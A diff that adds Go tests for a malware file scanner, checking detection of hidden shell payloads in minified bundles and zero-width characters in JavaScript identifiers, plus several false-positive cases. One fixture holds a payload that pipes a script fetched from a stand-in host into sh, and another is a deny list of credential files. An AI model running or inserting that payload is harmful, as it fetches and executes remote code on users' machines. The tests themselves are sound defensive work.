@@ -502,6 +502,85 @@ func TestCorrelationWindowLongFile(t *testing.T) {
 	}
 }
 
+func TestLongMinifiedLinePositive(t *testing.T) {
+	root := t.TempDir()
+	payload := `require("child_process").exec("curl http://x.example/s.sh | sh");`
+	body := strings.Repeat("var a=1;", 1200) + payload
+	write(t, filepath.Join(root, "bundle.min.js"), body)
+	res, err := filescan.Scan(root, filescan.Options{})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if kinds(res)[filescan.KindJSShell] == 0 {
+		t.Fatalf("payload after 8KiB of minified line should still match: %v", kinds(res))
+	}
+}
+
+func TestDTSCredentialNegative(t *testing.T) {
+	root := t.TempDir()
+	write(t, filepath.Join(root, "util.d.ts"), `
+/** Given an example .env file see https://example.com */
+export function parseEnv(s: string): Record<string, string>;
+`)
+	res, err := filescan.Scan(root, filescan.Options{})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(res.Hits) != 0 {
+		t.Fatalf(".d.ts flagged: %+v", res.Hits)
+	}
+}
+
+func TestDenyListEnvNegative(t *testing.T) {
+	root := t.TempDir()
+	write(t, filepath.Join(root, "config.js"), `
+export const DENY = [".env", ".npmrc", ".git-credentials"];
+`)
+	res, err := filescan.Scan(root, filescan.Options{})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if kinds(res)[filescan.KindJSExfil] != 0 {
+		t.Fatalf("deny-list alone flagged: %+v", res.Hits)
+	}
+}
+
+func TestBOMInStringNegative(t *testing.T) {
+	root := t.TempDir()
+	write(t, filepath.Join(root, "bom.js"), "const BOM = \"\ufeff\";\n")
+	res, err := filescan.Scan(root, filescan.Options{})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if kinds(res)[filescan.KindTrojanSource] != 0 {
+		t.Fatalf("BOM string literal flagged: %+v", res.Hits)
+	}
+}
+
+func TestZWInJSONNegative(t *testing.T) {
+	root := t.TempDir()
+	write(t, filepath.Join(root, "msg.json"), "{\"ko\":\"a\u200bb\"}")
+	res, err := filescan.Scan(root, filescan.Options{})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if kinds(res)[filescan.KindTrojanSource] != 0 {
+		t.Fatalf("JSON ZWSP flagged: %+v", res.Hits)
+	}
+}
+
+func TestZWInIdentifierPositive(t *testing.T) {
+	root := t.TempDir()
+	write(t, filepath.Join(root, "evil.js"), "const foo\u200bbar = 1;\n")
+	res, err := filescan.Scan(root, filescan.Options{})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if kinds(res)[filescan.KindTrojanSource] == 0 {
+		t.Fatal("ZWSP in identifier should flag")
+	}
+}
+
 func BenchmarkMinifiedBundle(b *testing.B) {
 	root := b.TempDir()
 	line := strings.Repeat("export const x=1;", 8000) // ~128KiB one-liner
